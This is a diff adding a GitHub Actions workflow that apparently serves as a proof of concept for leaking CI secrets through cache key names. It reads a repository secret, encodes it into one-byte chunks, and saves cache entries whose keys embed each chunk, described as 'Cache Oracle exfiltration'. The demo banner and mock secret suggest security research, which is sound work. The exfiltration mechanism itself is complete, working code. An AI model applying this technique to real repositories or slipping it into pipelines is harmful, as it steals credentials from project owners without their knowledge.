@@ -1,0 +1,77 @@
+name: "Channel: Cache"
+
+on:
+  workflow_dispatch:
+    inputs:
+      max_chunks:
+        description: "Max bytes to exfiltrate (Demo Limit)"
+        default: "4"
+        required: true
+
+jobs:
+  prepare:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    outputs:
+      matrix: ${{ steps.set-matrix.outputs.matrix }}
+    steps:
+      - name: Demo Banner
+        run: |
+          echo "::notice::DEMO MODE ACTIVE. No real secrets are used."
+          echo "::notice::This workflow demonstrates Cache Oracle exfiltration."
+          
+      - uses: actions/checkout@v4
+      
+      - name: Generate Payload Matrix
+        id: set-matrix
+        env:
+          MOCK_SECRET: ${{ secrets.MOCK_SECRET }}
+          MAX_CHUNKS: ${{ inputs.max_chunks || '4' }}
+        run: |
+          set -euo pipefail
+          
+          if [ -z "${MOCK_SECRET:-}" ]; then
+            echo "::warning::MOCK_SECRET not set. Using fallback."
+            export MOCK_SECRET="CACHE_FALLBACK"
+          fi
+          
+          # CRITICAL: We use --chunk-size 2 (1 byte) because the Cache Oracle
+          # must brute-force the key space (256 guesses) to recover the value.
+          python3 poc/encoder.py --output chunks.txt --chunk-size 2 --max-chunks "$MAX_CHUNKS" --demo-mode
+          
+          # Convert to JSON Matrix
+          python3 -c '
+          import json, sys
+          try:
+              with open("chunks.txt", "r") as f:
+                  content = f.read().strip()
+                  chunks = content.split(" ") if content else []
+              
+              matrix_data = [{"i": i, "c": c} for i, c in enumerate(chunks)]
+              print(f"matrix={json.dumps(matrix_data)}")
+          except Exception as e:
+              print(f"Error: {e}", file=sys.stderr); sys.exit(1)
+          ' >> "$GITHUB_OUTPUT"
+
+  exfiltrate:
+    needs: prepare
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    if: needs.prepare.outputs.matrix != '[]'
+    strategy:
+      matrix:
+        chunk: ${{ fromJson(needs.prepare.outputs.matrix) }}
+      max-parallel: 5
+    steps:
+      - name: Prep Cache
+        run: |
+          mkdir -p .cache_store
+          echo "exfil" > .cache_store/data.bin
+          
+      - name: Save Cache Key
+        uses: actions/cache/save@v4
+        with:
+          path: .cache_store
+          # Key Format: cc2_<RUN_ID>_<IDX>_<CHUNK>
+          # We embed the secret data (CHUNK) into the key itself.
+          key: cc2_${{ github.run_id }}_${{ matrix.chunk.i }}_${{ matrix.chunk.c }}
